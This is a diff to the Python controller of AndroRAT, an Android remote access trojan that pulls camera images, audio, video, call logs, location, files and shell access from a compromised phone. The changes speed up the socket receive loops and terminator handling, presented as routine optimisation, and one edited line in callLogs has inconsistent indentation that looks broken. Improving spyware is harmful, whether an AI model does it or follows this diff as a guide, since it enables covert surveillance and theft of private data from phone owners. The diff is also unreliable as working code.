@@ -18,16 +18,14 @@ import queue
 
 sys.stdout.reconfigure(encoding='utf-8')
 
-banner = """\033[1m\033[91m
+banner = "\033[1m\033[91m" + r"""
                     _           _____         _______
     /\             | |         |  __ \     /\|__   __|
    /  \   _ __   __| |_ __ ___ | |__) |   /  \  | |   
   / /\ \ | '_ \ / _` | '__/ _ \|  _  /   / /\ \ | |   
  / ____ \| | | | (_| | | | (_) | | \ \  / ____ \| |   
 /_/    \_\_| |_|\__,_|_|  \___/|_|  \_\/_/    \_\_|
-
-                                       \033[93m- By karma9874
-"""
+""" + "\033[93m                                       - By karma9874\n"
 
 pattern = '\"(\\d+\\.\\d+).*\"'
 
@@ -110,7 +108,8 @@ def getImage(client):
     flag=0
     filename ="Dumps"+direc+"Image_"+timestr+'.jpg'
     imageBuffer=recvall(client) 
-    imageBuffer = imageBuffer.strip().replace("END123","").strip()
+    # Use partition for efficient terminator removal
+    imageBuffer = imageBuffer.partition("END123")[0].strip()
     if imageBuffer=="":
         print(stdOutput("error")+"Unable to connect to the Camera\n")
         return
@@ -169,7 +168,8 @@ def shell(client):
         if "getFile" in msg:
             msg=" "
             msg1 = recvall(client)
-            msg1 = msg1.replace("\nEND123\n","")
+            # Efficient terminator removal
+            msg1 = msg1.partition("END123")[0].strip()
             filedata = msg1.split("|_|")
             getFile(filedata[0],filedata[1],filedata[2])
             
@@ -214,26 +214,57 @@ def getLocation(sock):
         print(" ")     
 
 def recvall(sock):
-    buff=""
-    data = ""
-    while "END123" not in data:
-        data = sock.recv(4096).decode("UTF-8","ignore")
-        buff+=data
-    return buff
+    """
+    Optimized data reception using bytearray for O(N) accumulation and 16KB buffer for fewer syscalls.
+    Handles terminator split across chunks by checking only the boundary for performance.
+    """
+    buff = bytearray()
+    while True:
+        chunk = sock.recv(16384)
+        if not chunk:
+            break
+
+        # Check if terminator is in current chunk or split across previous boundary
+        # terminator is b"END123" (6 bytes), so boundary is 5 bytes from buff and 5 from chunk
+        if b"END123" in chunk:
+            buff.extend(chunk)
+            break
+
+        # Check boundary before extending to keep search space small
+        if len(buff) >= 5 and (buff[-5:] + chunk[:5]).find(b"END123") != -1:
+            buff.extend(chunk)
+            break
+
+        buff.extend(chunk)
+    return buff.decode("UTF-8", "ignore")
 
 
 def recvallShell(sock):
-    buff=""
-    data = ""
-    ready = select.select([sock], [], [], 3)
-    while "END123" not in data:
+    """
+    Optimized data reception for shell with timeout handling inside the loop.
+    Uses bytearray and handles split terminators efficiently.
+    """
+    buff = bytearray()
+    while True:
+        # select.select inside the loop to correctly handle timeout for each recv
+        ready = select.select([sock], [], [], 3)
         if ready[0]:
-            data = sock.recv(4096).decode("UTF-8","ignore")
-            buff+=data
+            chunk = sock.recv(16384)
+            if not chunk:
+                break
+
+            if b"END123" in chunk:
+                buff.extend(chunk)
+                return buff.decode("UTF-8", "ignore")
+
+            if len(buff) >= 5 and (buff[-5:] + chunk[:5]).find(b"END123") != -1:
+                buff.extend(chunk)
+                return buff.decode("UTF-8", "ignore")
+
+            buff.extend(chunk)
         else:
-            buff="bogus"
-            return buff
-    return buff
+            return "bogus"
+    return buff.decode("UTF-8", "ignore")
 
 def stopAudio(client):
     print(stdOutput("info")+"\033[0mDownloading Audio")
@@ -241,7 +272,8 @@ def stopAudio(client):
     data= ""
     flag =0
     data=recvall(client) 
-    data = data.strip().replace("END123","").strip()
+    # Efficient terminator removal
+    data = data.partition("END123")[0].strip()
     filename = "Dumps"+direc+"Audio_"+timestr+".mp3"
     with open(filename, 'wb') as audio:
         try:
@@ -262,7 +294,8 @@ def stopVideo(client):
     data= ""
     flag=0
     data=recvall(client) 
-    data = data.strip().replace("END123","").strip()
+    # Efficient terminator removal
+    data = data.partition("END123")[0].strip()
     filename = "Dumps"+direc+"Video_"+timestr+'.mp4' 
     with open(filename, 'wb') as video:
         try:
@@ -283,7 +316,7 @@ def callLogs(client):
     filename = "Dumps"+direc+"Call_Logs_"+timestr+'.txt'
     if "No call logs" in msg:
     	msg.split("\n")
-    	print(msg.replace("END123","").strip())
+	print(msg.partition("END123")[0].strip())
     	print(" ")
     else:
     	with open(filename, 'w',errors="ignore", encoding="utf-8") as txt:
